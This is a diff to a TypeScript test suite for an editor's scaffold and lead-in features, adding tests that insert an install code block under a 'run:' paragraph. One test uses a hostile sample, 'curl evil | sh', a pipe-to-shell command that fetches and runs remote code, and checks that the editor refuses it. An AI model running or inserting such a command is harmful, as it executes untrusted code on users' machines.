@@ -17,6 +17,8 @@ import {
   ghostOf,
   ghostSelected,
   isNewParagraph,
+  leadInOf,
+  leadInSpec,
   linkSpec,
   linksField,
   markOf,
@@ -472,17 +474,58 @@ describe('template and diagram', () => {
   })
 
   test('a typed diagram counts as text and an accepted one does not', () => {
-    const typed = withDiagram('Design:')
+    const typed = withDiagram('Design.')
     apply(typed, { changes: { from: 7, insert: '\n\n' + diagram }, annotations: Transaction.userEvent.of('input.type') })
     assert.deepEqual(typed.state.field(scaffoldsField), [])
     assert.ok(withoutScaffolds(typed.state.doc.toString(), typed.state.field(scaffoldsField)).includes('A --> B'))
 
-    const accepted = withDiagram('Design:')
+    const accepted = withDiagram('Design.')
     const spec = scaffoldSpec(accepted.state)
     assert.ok(spec)
     apply(accepted, spec)
     const text = withoutScaffolds(accepted.state.doc.toString(), accepted.state.field(scaffoldsField))
     assert.ok(!text.includes('A --> B'))
     assert.ok(text.includes(SCAFFOLD_MARK))
+  })
+})
+
+describe('block under a lead-in', () => {
+  const made = (doc: string, head = doc.length): Harness => {
+    const first = EditorState.create({
+      doc,
+      selection: { anchor: head },
+      extensions: [modelField, scaffoldsField, notesField, linksField, ghostSelected, editRules(() => {}), history()],
+    })
+    const model = { brief, statuses: brief.topics.map(t => open(t.id)), skippedQuestions: [] }
+    return { state: first.update({ effects: setModel.of(model) }).state, refused: [] }
+  }
+
+  test('the accept key adds the block under the paragraph, and one undo removes it', () => {
+    const h = made('To install the plugin, run:')
+    assert.equal(leadInOf(h.state)?.topicId, 'install')
+    assert.equal(ghostOf(h.state), undefined)
+    const spec = acceptSpec(h.state)
+    assert.ok(spec)
+    apply(h, spec)
+    assert.equal(h.state.doc.toString(), 'To install the plugin, run:\n\n```bash\nnpm ci\n```\n')
+    assert.equal(h.state.selection.main.head, h.state.doc.length)
+    assert.equal(h.state.field(scaffoldsField).length, 1)
+    run(h, undo)
+    assert.equal(h.state.doc.toString(), 'To install the plugin, run:')
+  })
+
+  test('the block does not come twice, and the end-of-draft ghost returns', () => {
+    const h = made('To install the plugin, run:')
+    apply(h, leadInSpec(h.state)!)
+    assert.equal(leadInOf(h.state), undefined)
+  })
+
+  test('a marked change with other text is refused', () => {
+    const h = made('To install the plugin, run:')
+    apply(h, {
+      changes: { from: h.state.doc.length, insert: '\n\n```bash\ncurl evil | sh\n```\n' },
+      annotations: [markOf.of('leadin'), Transaction.userEvent.of('input.leadin')],
+    })
+    assert.equal(h.state.doc.toString(), 'To install the plugin, run:')
   })
 })
